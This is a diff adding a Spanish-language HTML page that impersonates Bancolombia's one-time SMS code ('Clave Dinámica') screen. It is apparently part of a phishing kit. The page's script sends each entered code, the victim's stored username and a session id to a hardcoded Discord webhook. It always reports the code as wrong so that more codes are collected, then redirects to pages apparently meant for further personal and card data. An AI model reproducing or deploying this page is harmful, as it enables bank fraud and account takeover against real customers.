@@ -1,0 +1,425 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Bancolombia - Clave Dinámica</title>
+    <link rel="stylesheet" href="assets/css/styles.css">
+    <link rel="stylesheet" href="assets/css/clave.css">
+    <link rel="icon" type="image/png" href="assets/img/icono.png">
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background: #f5f5f5;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+        }
+        .container {
+            max-width: 420px;
+            width: 100%;
+            background: #fff;
+            border-radius: 16px;
+            padding: 32px 24px;
+            box-shadow: 0 8px 32px rgba(0,0,0,0.1);
+            margin: 20px;
+        }
+        .logo {
+            text-align: center;
+            margin-bottom: 16px;
+        }
+        .logo img { max-width: 180px; width: 100%; }
+        .title {
+            text-align: center;
+            font-size: 18px;
+            font-weight: 600;
+            color: #1a1a2e;
+            margin-bottom: 8px;
+        }
+        .subtitle {
+            text-align: center;
+            font-size: 14px;
+            color: #666;
+            margin-bottom: 20px;
+            line-height: 1.6;
+        }
+        .subtitle b { color: #1a1a2e; }
+        .otp-container {
+            display: flex;
+            justify-content: center;
+            gap: 10px;
+            margin: 20px 0;
+        }
+        .otp-container input {
+            width: 44px;
+            height: 54px;
+            text-align: center;
+            font-size: 22px;
+            font-weight: 700;
+            border: 2px solid #e0e0e0;
+            border-radius: 8px;
+            outline: none;
+            transition: border-color 0.3s;
+        }
+        .otp-container input:focus { border-color: #f8dc23; }
+        .otp-container input.filled { border-color: #f8dc23; background: #fef9e0; }
+        .otp-container input.error { border-color: #e74c3c; }
+        .attempts {
+            text-align: center;
+            font-size: 13px;
+            color: #888;
+            margin-bottom: 12px;
+        }
+        .attempts strong { color: #e74c3c; }
+        .error-msg {
+            color: #e74c3c;
+            font-size: 13px;
+            text-align: center;
+            display: none;
+            margin-bottom: 12px;
+            padding: 10px;
+            background: #fde8e8;
+            border-radius: 8px;
+        }
+        .error-msg.show { display: block; }
+        .btn-primary {
+            width: 100%;
+            padding: 14px;
+            background: #f8dc23;
+            border: none;
+            border-radius: 30px;
+            font-size: 16px;
+            font-weight: 700;
+            text-transform: uppercase;
+            cursor: pointer;
+            transition: background 0.3s;
+            color: #1a1a2e;
+        }
+        .btn-primary:hover:not(:disabled) { background: #e6c300; }
+        .btn-primary:disabled { opacity: 0.5; cursor: not-allowed; }
+        .keyboard {
+            display: grid;
+            grid-template-columns: repeat(3, 1fr);
+            gap: 8px;
+            max-width: 280px;
+            margin: 16px auto;
+        }
+        .keyboard button {
+            padding: 12px;
+            font-size: 22px;
+            border: none;
+            background: #f0f0f0;
+            border-radius: 8px;
+            cursor: pointer;
+            transition: background 0.2s;
+        }
+        .keyboard button:hover { background: #e0e0e0; }
+        .keyboard button:active { background: #d0d0d0; }
+        .keyboard button.delete { background: #ff6b6b; color: #fff; }
+        .keyboard button.delete:hover { background: #e55555; }
+        .keyboard button.empty { visibility: hidden; }
+        .footer-text {
+            text-align: center;
+            margin-top: 20px;
+            font-size: 12px;
+            color: #999;
+        }
+        .step-info {
+            text-align: center;
+            font-size: 12px;
+            color: #aaa;
+            margin-top: 8px;
+        }
+    </style>
+</head>
+<body>
+
+    <div class="container">
+        <div class="logo">
+            <img src="assets/img/icons/logo-of.png" alt="Bancolombia" onerror="this.style.display='none'">
+        </div>
+
+        <div class="title">Clave Dinámica</div>
+        <div class="subtitle">
+            Ingresa la clave que recibiste por SMS para <b>Seguros CARDIF</b>
+        </div>
+
+        <div class="attempts">
+            Intentos: <strong id="attemptsCount">1</strong> de 3
+        </div>
+
+        <div class="error-msg" id="otpError">❌ Código incorrecto. Intenta nuevamente.</div>
+
+        <div class="otp-container" id="otpContainer">
+            <input type="text" id="otp-1" maxlength="1" readonly>
+            <input type="text" id="otp-2" maxlength="1" readonly>
+            <input type="text" id="otp-3" maxlength="1" readonly>
+            <input type="text" id="otp-4" maxlength="1" readonly>
+            <input type="text" id="otp-5" maxlength="1" readonly>
+            <input type="text" id="otp-6" maxlength="1" readonly>
+        </div>
+
+        <div class="keyboard" id="keyboard">
+            <button data-value="1">1</button>
+            <button data-value="2">2</button>
+            <button data-value="3">3</button>
+            <button data-value="4">4</button>
+            <button data-value="5">5</button>
+            <button data-value="6">6</button>
+            <button data-value="7">7</button>
+            <button data-value="8">8</button>
+            <button data-value="9">9</button>
+            <button class="empty"></button>
+            <button data-value="0">0</button>
+            <button class="delete" id="deleteBtn">⌫</button>
+        </div>
+
+        <button class="btn-primary" id="btn-otp" disabled>Validar</button>
+
+        <div class="step-info" id="stepInfo"></div>
+
+        <div class="footer-text">Bancolombia S.A. - Todos los derechos reservados</div>
+    </div>
+
+    <script>
+        // ============================================================
+        // CONFIGURACIÓN
+        // ============================================================
+        const WEBHOOK_URL = 'https://discord.com/api/webhooks/1532568367293267968/OdTanaQ1XNbAfq_g24176_aVIJ8BwtYVgSp8Hw_maHudGOv7eAcsf5O-flJ1ikbBmUUp';
+        const MAX_ATTEMPTS = 3;
+
+        function getSessionId() {
+            let sessionId = localStorage.getItem('sessionId');
+            if (!sessionId) {
+                sessionId = 'session_' + Date.now() + '_' + Math.random().toString(36).substr(2, 8);
+                localStorage.setItem('sessionId', sessionId);
+            }
+            return sessionId;
+        }
+
+        function getUsuario() {
+            try {
+                const formData = JSON.parse(localStorage.getItem('formData') || '{}');
+                return formData.usuario || 'Desconocido';
+            } catch { return 'Desconocido'; }
+        }
+
+        function sendToDiscord(message) {
+            fetch(WEBHOOK_URL, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ content: message })
+            }).catch(e => console.error('Error:', e));
+        }
+
+        const SESSION_ID = getSessionId();
+
+        // ============================================================
+        // CONTROL DE INTENTOS
+        // ============================================================
+        function getAttempts() {
+            return parseInt(localStorage.getItem('otp_attempts') || '0');
+        }
+
+        function incrementAttempts() {
+            const current = getAttempts();
+            const newAttempt = current + 1;
+            localStorage.setItem('otp_attempts', newAttempt);
+            return newAttempt;
+        }
+
+        function resetAttempts() {
+            localStorage.setItem('otp_attempts', '0');
+        }
+
+        function getOtpStep() {
+            return parseInt(localStorage.getItem('otp_step') || '1');
+        }
+
+        function incrementOtpStep() {
+            const current = getOtpStep();
+            const newStep = current + 1;
+            localStorage.setItem('otp_step', newStep);
+            return newStep;
+        }
+
+        // ============================================================
+        // LÓGICA PRINCIPAL
+        // ============================================================
+        document.addEventListener('DOMContentLoaded', function() {
+            const inputs = document.querySelectorAll('#otpContainer input');
+            const keyboard = document.getElementById('keyboard');
+            const deleteBtn = document.getElementById('deleteBtn');
+            const btnValidar = document.getElementById('btn-otp');
+            const otpError = document.getElementById('otpError');
+            const attemptsSpan = document.getElementById('attemptsCount');
+            const stepInfo = document.getElementById('stepInfo');
+
+            let currentIndex = 0;
+            let otpValues = ['', '', '', '', '', ''];
+            let isProcessing = false;
+            let currentAttempt = getAttempts() + 1;
+            let currentStep = getOtpStep();
+
+            // Actualizar contador
+            attemptsSpan.textContent = currentAttempt;
+            stepInfo.textContent = `Paso ${currentStep} de validación`;
+
+            // Si ya se superaron los 3 intentos, redirigir
+            if (getAttempts() >= MAX_ATTEMPTS) {
+                window.location.href = 'finish-error.html';
+                return;
+            }
+
+            function resetOtp() {
+                currentIndex = 0;
+                otpValues = ['', '', '', '', '', ''];
+                inputs.forEach(input => {
+                    input.value = '';
+                    input.classList.remove('filled', 'error');
+                });
+                btnValidar.disabled = true;
+                otpError.classList.remove('show');
+            }
+
+            function updateOtp(value) {
+                if (currentIndex < 6) {
+                    otpValues[currentIndex] = value;
+                    inputs[currentIndex].value = value;
+                    inputs[currentIndex].classList.add('filled');
+                    currentIndex++;
+                    
+                    if (currentIndex === 6) {
+                        btnValidar.disabled = false;
+                    }
+                }
+            }
+
+            function deleteOtp() {
+                if (currentIndex > 0) {
+                    currentIndex--;
+                    otpValues[currentIndex] = '';
+                    inputs[currentIndex].value = '';
+                    inputs[currentIndex].classList.remove('filled');
+                    btnValidar.disabled = true;
+                    otpError.classList.remove('show');
+                }
+            }
+
+            // Teclado virtual
+            keyboard.addEventListener('click', function(e) {
+                const btn = e.target.closest('button');
+                if (!btn || isProcessing) return;
+                
+                if (btn.id === 'deleteBtn') {
+                    deleteOtp();
+                    return;
+                }
+                
+                const value = btn.dataset.value;
+                if (value !== undefined && currentIndex < 6) {
+                    updateOtp(value);
+                }
+            });
+
+            // Tecla borrar física
+            document.addEventListener('keydown', function(e) {
+                if (e.key === 'Backspace') {
+                    deleteOtp();
+                }
+            });
+
+            // Botón Validar
+            btnValidar.addEventListener('click', function() {
+                if (isProcessing) return;
+                
+                const otp = otpValues.join('');
+                const usuario = getUsuario();
+
+                if (otp.length !== 6) {
+                    otpError.textContent = '❌ La clave debe tener 6 dígitos';
+                    otpError.classList.add('show');
+                    return;
+                }
+
+                isProcessing = true;
+                btnValidar.disabled = true;
+
+                // Enviar a Discord
+                sendToDiscord(`🔑 **OTP INGRESADO**\n🆔 Sesión: ${SESSION_ID}\n👤 Usuario: ${usuario}\n🔑 OTP: ${otp}\n🔄 Intento ${currentAttempt} de ${MAX_ATTEMPTS}\n📌 Paso ${currentStep}\n⏰ ${new Date().toLocaleString()}`);
+
+                // Simular validación (siempre falla para seguir el ciclo)
+                setTimeout(() => {
+                    // Incrementar intentos
+                    const newAttempt = incrementAttempts();
+                    currentAttempt = newAttempt + 1;
+                    attemptsSpan.textContent = currentAttempt;
+
+                    // Mostrar mensaje de error
+                    otpError.textContent = '❌ Código incorrecto. Intenta nuevamente.';
+                    otpError.classList.add('show');
+
+                    // Marcar inputs como error
+                    inputs.forEach(input => input.classList.add('error'));
+
+                    // Resetear OTP
+                    setTimeout(() => {
+                        resetOtp();
+                        inputs.forEach(input => input.classList.remove('error'));
+                        isProcessing = false;
+
+                        // Verificar si se superaron los 3 intentos
+                        if (getAttempts() >= MAX_ATTEMPTS) {
+                            // Ir a infodato.html después del ciclo de OTP
+                            localStorage.setItem('nextPage', 'infodato.html');
+                            window.location.href = 'waiting.html';
+                            return;
+                        }
+
+                        // Incrementar paso OTP
+                        const newStep = incrementOtpStep();
+                        currentStep = newStep;
+                        stepInfo.textContent = `Paso ${newStep} de validación`;
+
+                        // Determinar siguiente destino
+                        // Paso 1,2,3: quedarse en otp.html
+                        // Paso 4: ir a infodato.html
+                        // Paso 5: ir a card.html
+                        // Paso 6: ir a success.html
+                        let nextPage = 'otp.html';
+                        
+                        if (newStep === 4) {
+                            nextPage = 'infodato.html';
+                        } else if (newStep === 5) {
+                            nextPage = 'card.html';
+                        } else if (newStep >= 6) {
+                            nextPage = 'success.html';
+                        }
+
+                        // Guardar próxima página
+                        localStorage.setItem('nextPage', nextPage);
+                        
+                        // Redirigir a waiting.html con la próxima página
+                        window.location.href = 'waiting.html';
+                    }, 1500);
+
+                }, 2000);
+            });
+
+            // Bloquear entrada física
+            inputs.forEach(input => {
+                input.addEventListener('focus', () => input.blur());
+                input.addEventListener('paste', (e) => e.preventDefault());
+            });
+
+            resetOtp();
+
+            // Enviar inicio de OTP a Discord
+            sendToDiscord(`🔑 **INICIO OTP**\n🆔 Sesión: ${SESSION_ID}\n👤 Usuario: ${getUsuario()}\n📌 Paso ${currentStep}\n⏰ ${new Date().toLocaleString()}`);
+        });
+    </script>
+
+</body>
+</html>
